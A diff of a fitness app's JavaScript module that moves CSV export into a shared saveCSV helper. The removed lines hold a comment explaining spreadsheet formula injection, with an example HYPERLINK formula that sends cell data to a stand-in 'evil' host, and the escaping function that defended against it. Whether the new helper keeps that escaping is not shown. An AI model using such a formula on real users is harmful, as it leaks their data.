@@ -6,7 +6,7 @@
 // ═══════════════════════════════════════════
 
 import { state, save, updateProfile, formatWeight, toDisplayWeight, toStoredWeight, weightUnitLabel, displayName, localDateStr, setGoals, setExPref, cleanText } from '../store.js';
-import { deliver } from './photo-share.js';
+import { deliver, saveCSV } from './photo-share.js';
 import { weeklyGoal } from '../engine/gamify.js';
 import { buildPhaseWorkouts, buildTargets, goalNotes } from '../engine/generator.js';
 import { GOAL_OPTIONS, LEVEL_OPTIONS, EXERCISES, goalsOf, goalNames, exerciseAvailable, toItemSet } from '../data/exercises.js';
@@ -370,19 +370,7 @@ window.exportCSV = (type) => {
   };
   const rows = exporters[type]?.();
   if (!rows || rows.length <= 1) { toast('No data to export yet', { type: 'danger' }); return; }
-  // Quoting is not enough on its own: Excel and Sheets still evaluate a cell
-  // whose text begins with =, +, - or @, so an exported note of
-  // `=HYPERLINK("http://evil/?"&A1)` runs when the file is opened. Prefixing a
-  // single quote makes the spreadsheet treat it as text. Notes are the user's
-  // own, but they can also arrive from an imported backup or a third-party CSV.
-  const csvCell = (c) => {
-    const v = String(c ?? '');
-    const safe = /^[=+\-@\t\r]/.test(v) ? `'${v}` : v;
-    return `"${safe.replace(/"/g, '""')}"`;
-  };
-  const csv  = rows.map(r => r.map(csvCell).join(',')).join('\n');
-  const blob = new Blob([csv], { type: 'text/csv' });
-  deliver(blob, `fitness-forge-${type}-${localDateStr()}.csv`);
+  saveCSV(rows, type);
 };
 
 window.resetAsk = () => sheet({ id: 'reset-ask', title: 'Delete everything?', body: '<p>Every workout, measurement, note and photo on this device goes, with the copies kept of them. A backup file you saved somewhere else is not touched.</p>', foot: '<button class="btn btn-danger btn-lg w100" onclick="closeSheet(\'reset-ask\');resetProgram()">Delete everything</button>' });
